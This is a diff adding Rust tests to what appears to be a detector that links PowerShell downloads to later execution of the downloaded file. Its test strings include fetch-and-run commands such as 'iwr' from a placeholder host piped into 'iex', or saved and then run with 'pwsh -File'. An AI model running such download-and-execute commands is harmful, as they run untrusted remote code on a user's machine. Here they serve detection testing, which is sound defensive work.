@@ -55,6 +55,65 @@ fn a_url_option_beside_the_downloaded_url_leaves_the_saved_name_known() {
     );
 }
 
+/// PowerShell takes a parameter's value after a colon and its name shortened.
+#[test]
+fn every_spelling_of_out_file_names_the_saved_file() {
+    const FETCH: &str = "iwr https://drop.example.invalid/i.ps1";
+    let missed = [
+        "-OutFile i.ps1",
+        "-OutFile:i.ps1",
+        "-outfile:i.ps1",
+        "-OutF i.ps1",
+        "-OutF:i.ps1",
+        "\u{2013}OutFile i.ps1",
+        "-OutFile: i.ps1",
+        "-UserAgent 'a (b' -OutFile i.ps1",
+    ]
+    .into_iter()
+    .filter(|option| links(&format!("{FETCH} {option}"), "pwsh -File i.ps1") != [true; 2])
+    .collect::<Vec<_>>();
+    assert!(missed.is_empty(), "not linked: {missed:#?}");
+    // `-OutVariable` saves no file, and `-OutV` is short for it.
+    for option in ["-OutVariable i.ps1", "-OutV:i.ps1"] {
+        all(&format!("{FETCH} {option}"), &["pwsh -File i.ps1"], false);
+    }
+}
+
+/// A path with blanks is one path, attached or not.
+#[test]
+fn a_quoted_out_file_with_blanks_names_the_saved_file() {
+    for option in ["-OutFile 'my i.ps1'", "-OutFile:'my i.ps1'"] {
+        let save = format!("iwr https://drop.example.invalid/i.ps1 {option}");
+        all(&save, &["pwsh -File 'my i.ps1'"], true);
+    }
+}
+
+/// Whether the response goes down the pipe does not depend on whether the name of
+/// the file it is saved to is known.
+#[test]
+fn a_saved_response_is_piped_on_only_with_pass_thru() {
+    for (options, piped) in [
+        ("", true),
+        ("-OutFile i.ps1", false),
+        ("-OutFile:i.ps1", false),
+        ("-OutFile:'my i.ps1'", false),
+        ("-OutFile $file", false),
+        ("-OutFile:$file", false),
+        ("-OutFile (Join-Path $env:TEMP i.ps1)", false),
+        ("-OutFile i.ps1 -PassThru", true),
+        ("-OutFile:i.ps1 -PassThru", true),
+        ("-OutFile:i.ps1 -Pass", true),
+        ("-OutFile:$file -PassThru", true),
+        ("-PassThru:$true -OutFile:i.ps1", true),
+        ("-OutFile:i.ps1 -PassThru:$keep", true),
+        ("-OutFile:i.ps1 -PassThru:$false", false),
+        ("-OutFile:$null", true),
+    ] {
+        let command = format!("iwr https://drop.example.invalid/i.ps1 {options} | iex");
+        assert_eq!(linked(&command), piped, "{command}");
+    }
+}
+
 /// Where a later command stands is not known, so a file saved below a directory
 /// also links by its bare name.
 #[test]
